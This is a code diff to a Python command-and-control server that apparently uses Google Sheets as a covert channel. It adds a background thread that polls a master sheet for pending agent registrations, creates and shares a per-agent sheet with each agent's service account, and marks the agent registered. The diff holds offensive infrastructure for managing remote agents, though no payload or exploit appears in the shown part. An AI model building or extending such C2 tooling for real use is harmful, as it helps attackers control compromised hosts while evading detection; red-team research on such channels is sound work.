@@ -9,10 +9,8 @@ import time
 from pathlib import Path
 import sys
 
-# Add parent directory to path for imports
-_parent_dir = str(Path(__file__).parent.parent)
-if _parent_dir not in sys.path:
-    sys.path.insert(0, _parent_dir)
+# Setup project imports
+from common import import_helper
 
 from common.config import (
     MASTER_SHEET_ID,
@@ -45,6 +43,7 @@ class C2Server:
         self.file_reconstructor = FileReconstructor()
         self.active_agents = {}  # agent_id -> AgentSession
         self.running = False
+        self.registration_monitor_enabled = True  # Enable automatic agent provisioning
 
     def _ensure_master_sheet(self):
         """Ensure master sheet exists, create if needed"""
@@ -66,6 +65,102 @@ class C2Server:
             print(f"[*] Creating new master sheet...")
             MASTER_SHEET_ID = auto_setup_master()
             return MASTER_SHEET_ID
+
+    def monitor_registrations(self):
+        """
+        Monitor master sheet for pending agent registrations and provision sheets
+
+        This implements the hybrid OAuth/Service Account architecture:
+        1. Agent writes registration request (status='pending')
+        2. C2 detects pending registration
+        3. C2 creates agent sheet using OAuth (YOUR 15 GB quota)
+        4. C2 shares sheet with agent's service account
+        5. C2 updates master with sheet_id (status='registered')
+        6. Agent polls and retrieves sheet_id
+        """
+        print("[*] Registration monitor started")
+        print("[*] Will provision sheets for pending agents...")
+
+        from common.sheet_manager import AgentSheetManager
+
+        while self.running and self.registration_monitor_enabled:
+            try:
+                # Get agents waiting for sheet provisioning
+                pending = self.master_manager.get_pending_registrations()
+
+                if pending:
+                    print(f"\n[!] Found {len(pending)} pending registration(s)")
+
+                for agent in pending:
+                    agent_id = agent.get('Agent_ID')
+                    sa_email = agent.get('SA_Email')
+                    hostname = agent.get('Hostname', 'unknown')
+
+                    if not agent_id or not sa_email:
+                        print(f"[!] Invalid registration (missing agent_id or sa_email): {agent}")
+                        continue
+
+                    print(f"\n[*] Provisioning sheet for agent: {agent_id[:8]}...")
+                    print(f"    Hostname: {hostname}")
+                    print(f"    SA Email: {sa_email}")
+
+                    try:
+                        # Create dedicated agent sheet (uses OAuth automatically)
+                        sheet_title = f"Agent_{agent_id[:8]}"
+                        print(f"[*] Creating sheet: {sheet_title}")
+                        sheet_id = self.master_manager.create_sheet(sheet_title)
+                        print(f"[+] Sheet created: {sheet_id}")
+
+                        # Initialize agent sheet with proper tabs
+                        print(f"[*] Initializing sheet tabs...")
+                        agent_manager = AgentSheetManager(C2_CREDENTIALS, sheet_id)
+                        agent_manager.initialize_agent_sheet()
+                        print(f"[+] Sheet initialized")
+
+                        # Share sheet with agent's service account
+                        print(f"[*] Sharing sheet with agent's service account...")
+                        self.master_manager.share_sheet(
+                            sheet_id,
+                            sa_email,
+                            role='writer',
+                            notify=False  # Don't email service accounts
+                        )
+                        print(f"[+] Sheet shared with {sa_email}")
+
+                        # Update master registration with sheet_id and status
+                        print(f"[*] Updating master registration...")
+                        self.master_manager.update_agent_sheet_id(
+                            agent_id,
+                            sheet_id,
+                            status='registered'
+                        )
+
+                        print(f"[+] Agent {agent_id[:8]}... provisioned successfully!")
+                        print(f"    Sheet ID: {sheet_id}")
+                        print(f"    Status: pending → registered")
+
+                    except Exception as e:
+                        print(f"[!] Failed to provision agent {agent_id[:8]}...: {e}")
+                        import traceback
+                        traceback.print_exc()
+
+                        # Update status to 'error' so we don't retry indefinitely
+                        try:
+                            self.master_manager.update_agent_status(agent_id, 'error')
+                        except:
+                            pass
+
+                # Sleep before next check
+                time.sleep(10)  # Check every 10 seconds
+
+            except KeyboardInterrupt:
+                print("\n[*] Registration monitor stopped by user")
+                break
+            except Exception as e:
+                print(f"[!] Registration monitor error: {e}")
+                time.sleep(10)  # Continue monitoring even after errors
+
+        print("[*] Registration monitor stopped")
 
     def discover_agents(self):
         """Poll master sheet for registered agents"""
@@ -207,9 +302,24 @@ class C2Server:
         print(f"\n[*] Master Sheet ID: {self.master_sheet_id}")
         print(f"[*] Master poll interval: {MASTER_POLL_INTERVAL}s")
         print(f"[*] Agent monitor interval: {AGENT_MONITOR_INTERVAL}s")
-        print("\n[*] Monitoring for agents...\n")
+        print(f"[*] Registration monitor: {'ENABLED' if self.registration_monitor_enabled else 'DISABLED'}")
+        print("\n[*] Starting background services...\n")
 
         self.running = True
+
+        # Start registration monitor in background thread
+        import threading
+        if self.registration_monitor_enabled:
+            registration_thread = threading.Thread(
+                target=self.monitor_registrations,
+                daemon=True,
+                name="RegistrationMonitor"
+            )
+            registration_thread.start()
+            print("[+] Registration monitor started in background")
+
+        print("\n[*] Monitoring for agents...\n")
+
         last_master_poll = 0
         iteration = 0
 
